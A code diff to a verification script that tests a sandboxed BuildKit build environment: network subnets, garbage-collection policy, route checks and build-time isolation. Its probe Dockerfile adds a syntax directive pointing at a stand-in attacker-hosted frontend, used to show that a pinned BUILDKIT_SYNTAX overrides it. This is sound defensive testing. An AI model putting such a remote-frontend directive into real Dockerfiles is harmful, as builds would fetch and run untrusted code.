@@ -126,6 +126,11 @@ assert.equal(
   'unix:///run/user/1000/buildkit/buildkitd.sock',
   'Expected worker to target isolated buildkit over unix:///run/user/1000/buildkit/buildkitd.sock'
 );
+assert.equal(
+  cfg.networks?.['build-net']?.ipam?.config?.[0]?.subnet,
+  '172.30.1.0/24',
+  'Expected build-net default subnet to be 172.30.1.0/24 (avoiding AWS default VPC 172.31.0.0/16)'
+);
 
 // Verify Postgres mounts 0001_initial_schema.sql into /docker-entrypoint-initdb.d and Redis persists AOF to redis_data
 const pgVolumes = cfg.services?.postgres?.volumes ?? [];
@@ -435,8 +440,8 @@ if [[ "$(uname -s)" == "Linux" ]]; then
     docker network create \
       --driver bridge \
       -o com.docker.network.bridge.name=br-reapd-build \
-      --subnet 172.31.0.0/24 \
-      --gateway 172.31.0.1 \
+      --subnet 172.30.1.0/24 \
+      --gateway 172.30.1.1 \
       --label "com.docker.compose.project=$BK_COMPOSE_PROJECT" \
       --label "com.docker.compose.network=build-net" \
       "$BUILD_SMOKE_NET" >/dev/null
@@ -596,6 +601,16 @@ if [[ "$(uname -s)" == "Linux" ]]; then
   fi
   echo "   ✅ Confirmed Compose prod buildkit ($BUILDKIT_SMOKE_CTR, vol=$BUILDKIT_SOCK_VOL) is healthy under apparmor=reapd-buildkit with apparmor_restrict_unprivileged_userns=1"
 
+  # Verify BuildKit GC policy is parsed with explicit reservedSpace=2GB and maxUsedSpace=10GB
+  BK_WORKERS_VERBOSE="$(docker exec "$BUILDKIT_SMOKE_CTR" buildctl --addr unix:///run/user/1000/buildkit/buildkitd.sock debug workers -v)"
+  if ! grep -Eq 'Reserved space:[[:space:]]+2GB' <<<"$BK_WORKERS_VERBOSE" \
+    || ! grep -Eq 'Maximum used space:[[:space:]]+10GB' <<<"$BK_WORKERS_VERBOSE"; then
+    echo "❌ FAIL: expected buildctl debug workers -v to report Reserved space: 2GB and Maximum used space: 10GB"
+    echo "$BK_WORKERS_VERBOSE"
+    exit 1
+  fi
+  echo "   🧹 Confirmed BuildKit GC policy (Reserved space: 2GB, Maximum used space: 10GB)"
+
   # Confirm unused 172.31.255.1 probe IP is not claimed by any Docker network or specific host route
   UNUSED_172_IP="172.31.255.1"
   DOCKER_NET_IDS="$(docker network ls -q)"
@@ -617,7 +632,8 @@ for (const cidr of subnetsRaw.trim().split(/\s+/).filter(Boolean)) {
 }
 NODE_EOF
   ROUTE_172="$(ip -o route get "$UNUSED_172_IP" 2>/dev/null || true)"
-  if [[ -z "$ROUTE_172" ]] || grep -Eq 'dev (br-|docker0|lo)\b' <<<"$ROUTE_172" || ip -o route show | grep -qE '^172\.31\.255\.'; then
+  ALL_HOST_ROUTES="$(ip -o route show)"
+  if [[ -z "$ROUTE_172" ]] || grep -Eq 'dev (br-|docker0|lo)\b' <<<"$ROUTE_172" || grep -qE '^172\.31\.255\.' <<<"$ALL_HOST_ROUTES"; then
     echo "❌ FAIL: $UNUSED_172_IP is routed to a local/Docker interface or specific host route: $ROUTE_172"
     exit 1
   fi
@@ -652,7 +668,9 @@ NODE_EOF
   TMP_BUILD_PROBE_DIR="$(mktemp -d /tmp/reapd-phase7-build-probe-XXXXXX)"
   chmod 0755 "$TMP_BUILD_PROBE_DIR"
   cat >"$TMP_BUILD_PROBE_DIR/Dockerfile" <<EOF
+# syntax=invalid.example.invalid/attacker/bogus-frontend:latest
 FROM node:22-alpine
+RUN --mount=type=cache,id=phase7-smoke-cache,target=/tmp/reapd-smoke-cache sh -eu -c 'touch /tmp/reapd-smoke-cache/ok && test -f /tmp/reapd-smoke-cache/ok'
 RUN node -e ' \
   const net = require("node:net"); \
   const targets = [ \
@@ -696,6 +714,7 @@ EOF
       docker buildx create --driver remote --name reapd-isolated-buildkit unix:///run/user/1000/buildkit/buildkitd.sock >/dev/null
       docker buildx build \
         --builder reapd-isolated-buildkit \
+        --build-arg BUILDKIT_SYNTAX=dockerfile.v0 \
         --build-arg BUILDKIT_CACHE_MOUNT_NS=Sandesh282/reapd \
         --progress=plain \
         --no-cache \
@@ -704,6 +723,7 @@ EOF
         /probe
       docker buildx build \
         --builder reapd-isolated-buildkit \
+        --build-arg BUILDKIT_SYNTAX=dockerfile.v0 \
         --progress=plain \
         --no-cache \
         --network none \
@@ -772,6 +792,7 @@ EOF
       docker buildx create --driver remote --name reapd-isolated-buildkit unix:///run/user/1000/buildkit/buildkitd.sock >/dev/null
       docker buildx build \
         --builder reapd-isolated-buildkit \
+        --build-arg BUILDKIT_SYNTAX=dockerfile.v0 \
         --progress=plain \
         --no-cache \
         --network none \
@@ -780,7 +801,7 @@ EOF
         --tag '$BUILD_PROBE_IMAGE' \
         /probe
     "
-  echo "✅ Verified BuildKit build-time RUN isolation (Compose prod buildkit + restart persistence + AppArmor userns proof + all DROP counters + public registry HTTPS + --network=none)"
+  echo "✅ Verified BuildKit build-time RUN isolation (Compose prod buildkit + GC policy + BUILDKIT_SYNTAX=dockerfile.v0 + restart persistence + AppArmor userns proof + all DROP counters + public registry HTTPS + --network=none)"
 fi
 
 echo "✅ PASS: Phase 7a verification gate complete (prod Dockerfiles + compose + gVisor runsc + DOCKER-USER network isolation)"
